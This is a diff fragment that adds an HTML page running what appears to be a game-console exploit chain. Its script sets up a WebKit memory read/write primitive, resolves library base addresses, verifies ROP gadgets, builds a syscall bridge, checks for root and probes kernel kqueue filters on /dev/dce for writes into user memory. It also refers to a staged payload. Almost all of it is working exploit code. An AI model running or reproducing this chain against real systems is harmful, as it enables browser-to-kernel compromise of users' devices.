+      stop('payload staged (?stop=payload): ' + (pl.detail || pl.bytes + ' B'),
+           pl.ok ? 'PAYLOAD-READY' : 'PAYLOAD-BAD');
+    }
+
+    GJ.setPhase('webkit primitive');
+    const carrier = await establishPrimitive({
+      maxAttempts: 8,
+      onEvent: function (tag, detail, attempt) {
+        GJ.mark('prim', (attempt != null ? '[' + attempt + '] ' : '') + tag + (detail ? ' ' + detail : ''));
+      }
+    });
+    installWindowP(carrier, { promote: false });
+    if (!window.p) stop('window.p was not installed', 'NO-P');
+    P = window.p;
+    GJ.mark('pair', 'state=' + pairStatus.state + ' promoted=' + pairStatus.promoted);
+
+    const B = resolveBases();
+    GJ.mark('base', 'webkit=' + B.wk + ' libkernel=' + B.libk);
+    const G = verifyGadgets(B.wk);
+    GJ.mark('gadget', 'verified ' + Object.keys(G).length + '/15');
+    const stubs = scanStubs(B.libk);
+    BR = buildBridge(B, G, stubs);
+
+    const evBuf = new ArrayBuffer(32);
+    const outBuf = new ArrayBuffer(32 * 4);
+    const tsBuf = new ArrayBuffer(16);
+    evDv = new DataView(evBuf);
+    outDv = new DataView(outBuf);
+    tsDv = new DataView(tsBuf);
+    keep.push(evBuf, outBuf, tsBuf, evDv, outDv, tsDv);
+    evAddr = BR.bufAddr(evBuf);
+    outAddr = BR.bufAddr(outBuf);
+    tsAddr = BR.bufAddr(tsBuf);
+
+    const uid = BR.call(SYS.getuid).i32;
+    GJ.mark('uid', String(uid));
+    if (uid === 0) stop('uid is already 0 - this console is already patched', 'ALREADY-ROOT');
+
+    GJ.setPhase('dce open');
+    dce = BR.call(SYS.open, cstr('/dev/dce'), O_RDWR).i32;
+    lastErrno = dce < 0 ? BR.errno() : 0;
+    GJ.mark('dce', 'open rv=' + dce + (dce < 0 ? ' errno=' + lastErrno : ''));
+    if (dce < 0) stop('open /dev/dce failed errno=' + lastErrno, 'NO-DCE');
+
+    kq = BR.call(SYS.kqueue).i32;
+    lastErrno = kq < 0 ? BR.errno() : 0;
+    GJ.mark('dce', 'kqueue rv=' + kq + (kq < 0 ? ' errno=' + lastErrno : ''));
+    if (kq < 0) stop('kqueue failed errno=' + lastErrno, 'NO-KQUEUE');
+
+    ctlOk = await control();
+    if (!ctlOk) GJ.mark('ctl', 'timer control failed - sweeping anyway');
+
+    const accepted = await pass1();
+    if (accepted.length) await pass2(accepted);
+    if (accepted.length) await pass3(accepted);
+
+    let hit = -1;
+    if (accepted.length) {
+      const canBuf = new ArrayBuffer(0x1000);
+      const canDv = new DataView(canBuf);
+      keep.push(canBuf, canDv);
+      hit = await pass4(accepted, BR.bufAddr(canBuf), canDv);
+    }
+
+    const plNote = ' · payload ' + (pl.ok ? 'verified' : 'unverified');
+    if (hit >= 0) {
+      outcome = { reason: 'canary changed at +0x' + hit.toString(16) + ' - kernel wrote into a user buffer' + plNote, verdict: 'CANARY-WRITE' };
+    } else if (accepted.length) {
+      outcome = { reason: 'filters ' + accepted.join(',') + ' accept EV_ADD; no user-memory write observed' + plNote, verdict: 'FILTERS-LIVE' };
+    } else {
+      outcome = {
+        reason: (ctlOk ? 'timer control ok; ' : 'timer control failed; ') +
+                'no dce filter accepted EV_ADD in -47..-12' + plNote,
+        verdict: ctlOk ? 'NO-FILTERS' : 'NO-BRIDGE'
+      };
+    }
+  } catch (e) {
+    if (e && e.stageStop) outcome = { reason: e.message, verdict: e.verdict };
+    else outcome = { reason: 'fatal', verdict: 'ERROR', fatal: e };
+  } finally {
+    try { if (kq >= 0 && BR) BR.call(SYS.close, kq); } catch (e) {}
+    try { if (dce >= 0 && BR) BR.call(SYS.close, dce); } catch (e) {}
+    try {
+      if (armed && mainMf && mainOrig) {
+        P.write8(mainMf, mainOrig);
+        armed = false;
+        GJ.mark('clean', 'math.expm1 restored');
+      }
+    } catch (e) {}
+    try { if (BR) GJ.mark('clean', 'dce=' + dce + ' kq=' + kq); } catch (e) {}
+  }
+
+  if (outcome.fatal) GJ.fatal(outcome.fatal);
+  else GJ.finish(outcome.reason, outcome.verdict, true);
+})();
+</script>
+</body>
+</html>
